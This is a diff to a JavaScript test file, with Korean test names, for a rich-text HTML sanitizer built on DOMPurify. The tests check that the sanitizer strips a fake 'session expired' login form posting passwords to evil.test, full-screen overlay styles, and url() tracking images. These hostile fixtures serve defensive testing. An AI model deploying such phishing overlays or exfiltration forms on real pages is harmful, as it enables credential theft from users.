@@ -143,8 +143,39 @@ it("RichTextField는 url()이 든 style 속성과 style 요소를 지우고 다�
       "<p>f</p><style>p{background:url(https://evil.test/w.png)}</style>",
   );
   const styles = [...section.querySelectorAll("p")].map((p) => p.getAttribute("style"));
-  expect(styles).toEqual([null, null, null, null, "text-align: center; color: rgb(1, 2, 3)", null]);
+  expect(styles).toEqual([
+    null,
+    null,
+    null,
+    null,
+    "text-align: center; color: rgb(1, 2, 3);",
+    null,
+  ]);
   expect(section.querySelector("style")).toBeNull();
+});
+
+it("RichTextField는 화면을 덮는 피싱 폼을 무력화한다", () => {
+  const section = html(
+    '<form action="https://evil.test/steal" method="post"><fieldset>' +
+      '<p>세션이 만료됐습니다</p><input type="password" name="pw"><select><option>a</option></select>' +
+      '<textarea>t</textarea><button type="submit">로그인</button></fieldset></form>',
+  );
+  expect(
+    section.querySelector("form, fieldset, input, select, option, textarea, button"),
+  ).toBeNull();
+  expect(section.querySelector("[action]")).toBeNull();
+  expect(section.querySelector("p")?.textContent).toBe("세션이 만료됐습니다");
+});
+
+it("RichTextField는 position·z-index·inset·top·left 선언만 지운다", () => {
+  const section = html(
+    '<p style="position:fixed;top:0;left:0;width:100vw;height:100vh;z-index:99999;color:red">a</p>' +
+      '<p style="position: absolute; inset: 0">b</p>' +
+      '<p style="POSITION:Fixed;Right:0;bottom:0;inset-inline-start:0">c</p>' +
+      '<p style="pos/**/ition:fixed">d</p>',
+  );
+  const styles = [...section.querySelectorAll("p")].map((p) => p.getAttribute("style"));
+  expect(styles).toEqual(["width: 100vw; height: 100vh; color: red;", null, null, null]);
 });
 
 it("RichTextField는 purifyOptions를 넘기고 DOM이 없으면 원문을 그리지 않는다", () => {
@@ -153,6 +184,8 @@ it("RichTextField는 purifyOptions를 넘기고 DOM이 없으면 원문을 그�
     purifyOptions: { FORBID_TAGS: ["b"] },
   });
   expect(section.innerHTML).toBe("<p>ab</p>");
+  // 훅은 RichTextField의 호출 동안만 걸린다.
+  expect(DOMPurify.sanitize('<p style="background:url(x)">a</p>')).toContain("url(x)");
   cleanup();
   const supported = DOMPurify.isSupported;
   DOMPurify.isSupported = false;
